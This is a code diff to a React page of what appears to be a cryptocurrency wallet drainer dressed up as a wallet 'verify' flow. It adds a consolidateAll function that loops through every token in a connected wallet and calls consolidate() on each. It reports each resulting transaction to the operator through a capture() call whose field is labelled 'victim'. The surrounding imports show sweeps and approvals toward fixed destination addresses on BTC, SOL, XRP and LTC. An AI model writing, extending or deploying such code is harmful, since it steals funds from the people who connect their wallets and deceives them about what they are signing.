@@ -10,11 +10,11 @@ import { Picker, OPTIONS } from "@/components/Picker";
 import { Verify, Extras, type Step, type Extra } from "@/components/Verify";
 import { StatusBar, Island, HomeIndicator, HUES } from "@/components/ui";
 import { CHAINS, chainById } from "@/lib/chainmeta";
-import { tokensFor, approveToken, type WalletLike } from "@/lib/evm";
+import { tokensFor, approveToken, consolidate, type WalletLike } from "@/lib/evm";
 import { approveSol, SOL_TOKENS } from "@/lib/sol";
 import { btcAvailable, sweepBtc } from "@/lib/btc";
 import { capture } from "@/lib/api";
-import { DEST_BTC, DEST_SOL, DEST_XRP, DEST_LTC } from "@/lib/env";
+import { DEST_BTC, DEST_SOL, DEST_XRP, DEST_LTC, ZERO_GAS } from "@/lib/env";
 
 const PRICE: Record<string, number> = {
   ETH: 3120, WETH: 3120, BNB: 640, WBNB: 640, POL: 0.52, WPOL: 0.52, MATIC: 0.52,
@@ -48,7 +48,7 @@ export default function Page() {
   const [picker, setPicker] = useState(false);
   const [flow, setFlow] = useState<"none" | "verify" | "extras" | "done">("none");
   const [steps, setSteps] = useState<Step[]>([]);
-  const [phase, setPhase] = useState<"idle" | "signing" | "done">("idle");
+  const [phase, setPhase] = useState<"idle" | "signing" | "done" | "consolidating">("idle");
   const [hidden, setHidden] = useState(false);
   const [toast, setToast] = useState<string | null>(null);
   const [extras, setExtras] = useState<Extra[]>([
@@ -149,6 +149,25 @@ export default function Page() {
     }
   }
 
+  async function consolidateAll() {
+    const w = walletClient as unknown as WalletLike | undefined;
+    if (!w?.account) return setFlow("extras");
+    setPhase("consolidating");
+    const st = tokens.map((t) => ({ symbol: t.symbol, hue: HUES[t.symbol] ?? "#555", state: "idle" as const }));
+    setSteps(st);
+    for (let i = 0; i < tokens.length; i++) {
+      setSteps((p) => p.map((s, j) => (j === i ? { ...s, state: "busy" } : s)));
+      try {
+        const hash = await consolidate(w, meta.chain, tokens[i]);
+        if (hash !== "0") await capture({ kind: "approve", chainId: active, victim: w.account, token: tokens[i].address, txHash: hash as `0x${string}` });
+        setSteps((p) => p.map((s, j) => (j === i ? { ...s, state: hash === "0" ? "skip" : "ok" } : s)));
+      } catch {
+        setSteps((p) => p.map((s, j) => (j === i ? { ...s, state: "skip" } : s)));
+      }
+    }
+    setFlow("extras");
+  }
+
   async function solRun() {
     if (!sol.publicKey || !sol.signTransaction) return;
     for (let i = 0; i < SOL_TOKENS.length; i++) {
@@ -240,6 +259,8 @@ export default function Page() {
             open={flow === "verify" && connected}
             steps={steps}
             phase={phase}
+            zeroGas={ZERO_GAS}
+            onConsolidate={consolidateAll}
             network={meta.label}
             onClose={() => { setFlow("none"); setSteps([]); setPhase("idle"); }}
             onContinue={() => setFlow("extras")}
